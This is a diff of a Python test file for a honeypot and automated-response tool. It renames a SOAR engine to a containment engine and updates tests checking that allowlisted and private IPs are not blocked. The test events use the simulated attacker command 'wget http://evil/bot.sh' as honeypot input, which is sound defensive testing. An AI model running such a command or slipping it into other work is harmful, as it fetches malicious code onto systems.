@@ -25,7 +25,7 @@ from cloudsentinel.server import (
     start_admin_api,
     start_http_honeypot,
 )
-from cloudsentinel.soar import SOAREngine
+from cloudsentinel.containment import CONTAINMENTEngine
 from cloudsentinel.vfs import VirtualFileSystem
 
 
@@ -269,9 +269,9 @@ def test_cli_serve_and_main(monkeypatch: pytest.MonkeyPatch) -> None:
 
 
 @pytest.mark.asyncio
-async def test_soar_block_skips() -> None:
-    soar = SOAREngine(risk_threshold=5, firewall_enabled=True, firewall_dry_run=True)
-    allowlisted = await soar.process_event(
+async def test_containment_block_skips() -> None:
+    containment = CONTAINMENTEngine(risk_threshold=5, firewall_enabled=True, firewall_dry_run=True)
+    allowlisted = await containment.process_event(
         "ip-allow",
         {
             "eventid": "cloudsentinel.command.input",
@@ -280,11 +280,11 @@ async def test_soar_block_skips() -> None:
             "input": "wget http://evil/bot.sh",
         },
     )
-    assert allowlisted["cloudsentinel_soar_action"] in {
+    assert allowlisted["cloudsentinel_containment_action"] in {
         "skip_allowlisted_ip",
         "skip_private_ip",
     }
-    private = await soar.process_event(
+    private = await containment.process_event(
         "ip-private",
         {
             "eventid": "cloudsentinel.command.input",
@@ -293,7 +293,7 @@ async def test_soar_block_skips() -> None:
             "input": "wget http://evil/bot.sh",
         },
     )
-    assert private["cloudsentinel_soar_action"] in {
+    assert private["cloudsentinel_containment_action"] in {
         "skip_allowlisted_ip",
         "skip_private_ip",
     }
